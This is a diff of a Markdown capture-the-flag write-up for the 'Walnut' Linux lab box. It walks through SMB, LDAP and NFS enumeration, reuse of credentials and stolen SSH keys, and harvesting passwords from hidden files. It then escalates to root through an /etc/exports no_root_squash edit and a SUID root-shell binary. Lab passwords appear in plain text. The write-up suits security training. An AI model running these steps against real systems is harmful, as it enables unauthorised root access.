@@ -1,8 +1,33 @@
+---
+description: a cool linux boot to root box
+tags:
+  - smb
+  - bash
+  - nfs
+  - ldap
+---
+
 # Walnut
 
-# Enumeration
+{% embed url="https://www.hacksmarter.org/courses/966a53e1-2045-42c5-9724-0efbe438172e/" %}
 
-## Rustscan
+## Objective
+
+You have been assigned a penetration test on a critical Linux server in the client's environment. The primary objective is to gain root-level access to this system to demonstrate maximum impact from the engagement.
+
+## Initial Access
+
+The client has provided you with credentials for an "Assumed Breach" scenario.
+
+```
+username: larryburns
+password: IloveMontgommery!
+Host: walnut.local
+```
+
+## Enumeration
+
+### Rustscan
 
 ```
 └─# rustscan -a 10.1.1.121 -- -sC -sV -Pn -oA Nmap/
@@ -148,7 +173,7 @@ Host script results:
 |_clock-skew: -1s
 ```
 
-- First let’s the generate the hosts file
+* First let’s the generate the hosts file
 
 ```
 nxc smb 10.1.1.121 --generate-hosts-file hosts.txt
@@ -163,7 +188,7 @@ SMB         10.1.1.121      445    WALNUT           [*] Unix - Samba (name:WALNU
 
 Services : `SSH , SMB , NFS , LDAP`
 
-## SMB
+### SMB
 
 ```
 smbclient -L //10.1.1.121 -U 'larryburns%IloveMontgommery'
@@ -184,7 +209,7 @@ Unable to connect with SMB1 -- no workgroup available
 
 ```
 
-- `smbclient` was able to list shares where as `nxc` was not able to
+* `smbclient` was able to list shares where as `nxc` was not able to
 
 ```
 └─# nxc smb walnut -u larryburns -p 'IloveMontgommery!' --shares
@@ -197,7 +222,7 @@ SMB         10.1.1.121      445    WALNUT           [+] local\larryburns:IloveMo
 SMB         10.1.1.121      445    WALNUT           [-] Error enumerating shares: STATUS_ACCESS_DENIED
 ```
 
-- I tried to connect to the only interesting share i see which is `automation`
+* I tried to connect to the only interesting share i see which is `automation`
 
 ```
 smbclient //10.1.1.121/automation -U 'larryburns%IloveMontgommery!'
@@ -208,7 +233,7 @@ smbclient //10.1.1.121/automation -U 'larryburns%IloveMontgommery!'
 tree connect failed: NT_STATUS_ACCESS_DENIED
 ```
 
-## SSH
+### SSH
 
 ```
 ssh larryburns@walnut
@@ -220,11 +245,11 @@ larryburns@walnut's password:
 Permission denied, please try again.
 ```
 
-- No ssh access!
+* No ssh access!
 
-## Ldap
+### Ldap
 
-- Note that this is `openldap` not `microsoft ldap` which is used in `Active Directory` both has different syntax
+* Note that this is `openldap` not `microsoft ldap` which is used in `Active Directory` both has different syntax
 
 ```
 ldapsearch -x -H ldap://10.1.1.121 -D "uid=larryburns,ou=people,dc=walnut,dc=local" -w 'IloveMontgommery!' -b "dc=walnut,dc=local"
@@ -340,10 +365,12 @@ result: 0 Success
 # numEntries: 9
 ```
 
-- Here we find two Credentials
-1. automation:<REDACTED>
+* Here we find two Credentials
+
+1. automation:
 2. larryburns:e1NTSEF9amdUN0V4SEtocDVDQm92clBaYzhMYkJiNXVwK1JNcUI
-- But we already have creds for larryburns anyway it looks like base64 encoded
+
+* But we already have creds for larryburns anyway it looks like base64 encoded
 
 ```
 echo "e1NTSEF9amdUN0V4SEtocDVDQm92clBaYzhMYkJiNXVwK1JNcUI=" | base64 -d
@@ -354,7 +381,7 @@ echo "e1NTSEF9amdUN0V4SEtocDVDQm92clBaYzhMYkJiNXVwK1JNcUI=" | base64 -d
 {SSHA}jgT7ExHKhp5CBovrPZc8LbBb5up+RMqB
 ```
 
-- I tried to crack the hash
+* I tried to crack the hash
 
 ```
 hashcat -m 111 hash.txt /usr/share/wordlists/rockyou.txt
@@ -435,21 +462,21 @@ Stopped: Sat Dec  5 14:39:04 2026
 
 ```
 
-- But i was not able to since we already know the password
+* But i was not able to since we already know the password
 
-## NFS
+### NFS
 
 ```
 └─# showmount -e 10.1.1.121
 Export list for 10.1.1.121:
 ```
 
-- NFS shows nothing
+* NFS shows nothing
 
-# Access as automation
+## Access as automation
 
-- We use the credentials found from `ldap` to enumerate
-- I tried to use those creds for ssh but ssh only accepts key based auth
+* We use the credentials found from `ldap` to enumerate
+* I tried to use those creds for ssh but ssh only accepts key based auth
 
 ```
 ssh automation@walnut
@@ -460,7 +487,7 @@ ssh automation@walnut
 automation@walnut: Permission denied (publickey).
 ```
 
-- Now i tested the creds on `SMB`
+* Now i tested the creds on `SMB`
 
 ```
 nxc smb walnut.local -u automation -p '<REDACTED>' --shares
@@ -478,7 +505,7 @@ SMB         10.1.1.121      445    WALNUT           automation      READ,WRITE  
 SMB         10.1.1.121      445    WALNUT           IPC$                            IPC Service (walnut server (Samba, Ubuntu))
 ```
 
-- We see that we have read,write access on the share `automation`
+* We see that we have read,write access on the share `automation`
 
 ```
 smbclient //10.1.1.121/automation -U automation
@@ -507,11 +534,11 @@ getting file \.ssh\id_rsa of size 2610 as .ssh\id_rsa (2.4 KiloBytes/sec) (avera
 smb: \> exit
 ```
 
-- After connecting to the share `automation` we see that it is the home folder of the user `automation`
-- I grabbed the user’s `id_rsa` to connect via `SSh`
-- First fix the permissions over the `id_rsa` file
+* After connecting to the share `automation` we see that it is the home folder of the user `automation`
+* I grabbed the user’s `id_rsa` to connect via `SSh`
+* First fix the permissions over the `id_rsa` file
 
-### user.txt
+#### user.txt
 
 ```
 └─# chmod 600 id_rsa
@@ -538,8 +565,8 @@ automation@walnut:~$ cat user.txt
 <REDACTED>
 ```
 
-- We are able to `SSH` in and grab the `user.txt`
-- We also see that we have a folder called `scripts` we `cd` into the folder and see what it contains
+* We are able to `SSH` in and grab the `user.txt`
+* We also see that we have a folder called `scripts` we `cd` into the folder and see what it contains
 
 ```
 automation@walnut:~$ cd scripts/
@@ -547,7 +574,7 @@ automation@walnut:~/scripts$ ls
 logs  runScript.sh
 ```
 
-- We see what the `runScript.sh` file contains
+* We see what the `runScript.sh` file contains
 
 ```bash
 #!/bin/bash
@@ -560,10 +587,10 @@ DATE=`date +%d.%m.%Y-%Hh%m.%S`
 su - "$PARM1" -c "$PARM3" < /home/automation/.hidden/"$PARM2" > /home/automation/scripts/logs/"$1"-"$DATE".log
 ```
 
-- So what this script does is , It takes two arguments from the user 1st is `the user you want to run the 2nd argument as` the 2nd argument takes a `cmd` to be run
-- But the script also finds the md5 hash of the first argument which is `username` and pipes the input of the contents of the file `/home/automation/.hidden/md5(username)` and spits the output in `/home/automation/scripts/logs/username-date`
-- So when there is no `tty` to type password into , the file `/home/automation/.hidden/md5(username)` has the password of the user and the `su` cmd takes the password from that file
-- So now i try the user’s in the system
+* So what this script does is , It takes two arguments from the user 1st is `the user you want to run the 2nd argument as` the 2nd argument takes a `cmd` to be run
+* But the script also finds the md5 hash of the first argument which is `username` and pipes the input of the contents of the file `/home/automation/.hidden/md5(username)` and spits the output in `/home/automation/scripts/logs/username-date`
+* So when there is no `tty` to type password into , the file `/home/automation/.hidden/md5(username)` has the password of the user and the `su` cmd takes the password from that file
+* So now i try the user’s in the system
 
 ```bash
 automation@walnut:~/scripts$ cat /etc/passwd | cut -d ':' -f 1
@@ -607,7 +634,7 @@ localjob3
 localjob4
 ```
 
-- So the user’s we need to focus on is
+* So the user’s we need to focus on is
 
 ```bash
 localjob1
@@ -616,7 +643,7 @@ localjob3
 localjob4
 ```
 
-- Now find the md5 hashes of those 4 user’s and find the contents of that respective md5hash file in `/home/automation/.hidden` and get credentials for the 4 user’s
+* Now find the md5 hashes of those 4 user’s and find the contents of that respective md5hash file in `/home/automation/.hidden` and get credentials for the 4 user’s
 
 ```
 automation@walnut:~/.hidden$ echo -n 'localjob1' | md5sum | cut -d ' ' -f 1
@@ -636,8 +663,8 @@ localjob3:<REDACTED>
 localjob4:Q8NPUgCvuBQ636tzFBh3
 ```
 
-- For the user `localjob3` he’s original file is empty in `/home/automation/.hidden` but he has `backup` file
-- I have `su` into all the 4 user’s and tried `sudo -l` and found this with user `localjob3`
+* For the user `localjob3` he’s original file is empty in `/home/automation/.hidden` but he has `backup` file
+* I have `su` into all the 4 user’s and tried `sudo -l` and found this with user `localjob3`
 
 ```
 automation@walnut:~/scripts$ su localjob3
@@ -650,8 +677,8 @@ User localjob3 may run the following commands on walnut:
     (ALL) NOPASSWD: /usr/bin/systemctl restart nfs-kernel-server.service
 ```
 
-- We can able to restart the `nfs server` with `sudo` with `no password` which will make the service run as `root`
-- If we edit the `/etc/exports` file we can gain root access to the system
+* We can able to restart the `nfs server` with `sudo` with `no password` which will make the service run as `root`
+* If we edit the `/etc/exports` file we can gain root access to the system
 
 ```
 localjob3@walnut:/home/automation/scripts$ nano /etc/exports
@@ -669,15 +696,15 @@ localjob3@walnut:/home/automation/scripts$ cat /etc/exports
 / *(rw,sync,no_root_squash)
 ```
 
-- I have added entry of the directory `/`
-- I can do two things either get `root.txt` and end the `machine` or for fun get `get root shell`
-- First let’s restart the service
+* I have added entry of the directory `/`
+* I can do two things either get `root.txt` and end the `machine` or for fun get `get root shell`
+* First let’s restart the service
 
 ```
 localjob3@walnut:/home/automation/scripts$ sudo /usr/bin/systemctl restart nfs-kernel-server.service
 ```
 
-- Now let’s run `showmount` to find the available shares
+* Now let’s run `showmount` to find the available shares
 
 ```
 showmount -e 10.1.1.121
@@ -689,7 +716,7 @@ Export list for 10.1.1.121:
 / *
 ```
 
-- Now we mount the share to our `attacker’s system`
+* Now we mount the share to our `attacker’s system`
 
 ```
 └─# mkdir /tmp/walnut
@@ -697,9 +724,9 @@ Export list for 10.1.1.121:
 └─# mount -t nfs 10.1.1.121:/ /tmp/walnut
 ```
 
-### root.txt
+#### root.txt
 
-- We get our `root.txt`
+* We get our `root.txt`
 
 ```
 └─# cd /tmp/walnut
@@ -713,11 +740,11 @@ root.txt
 <REDACTED>
 ```
 
-# Access as root
+## Access as root
 
-- See that we have added the option `no_root_squash` to the share `/` on `NFS` on the `target system`
-- This option let’s us to create `root` files created on `attacker’s system` to be trusted and shows the file owner as `root` on the `target system`
-- We create `.c` file with the code
+* See that we have added the option `no_root_squash` to the share `/` on `NFS` on the `target system`
+* This option let’s us to create `root` files created on `attacker’s system` to be trusted and shows the file owner as `root` on the `target system`
+* We create `.c` file with the code
 
 ```c
 #include <stdlib.h>
@@ -731,25 +758,25 @@ int main() {
 }
 ```
 
-- We now compile it
+* We now compile it
 
 ```c
 gcc pwn.c -o pwn
 ```
 
-- We add `suid` bit to the file `pwn`
+* We add `suid` bit to the file `pwn`
 
 ```
  chmod 4755 pwn
 ```
 
-- We copy this file to `/home/automation` using `NFS` on the `target system`
-- We run the file `pwn`
+* We copy this file to `/home/automation` using `NFS` on the `target system`
+* We run the file `pwn`
 
 ```
 localjob3@walnut:/home/automation$./pwn
 root@walnut:/home/automation#
 ```
 
-- Now we have `root` shell
-- One more method is to add our `public key` to `authorized_keys` of `root`
+* Now we have `root` shell
+* One more method is to add our `public key` to `authorized_keys` of `root`
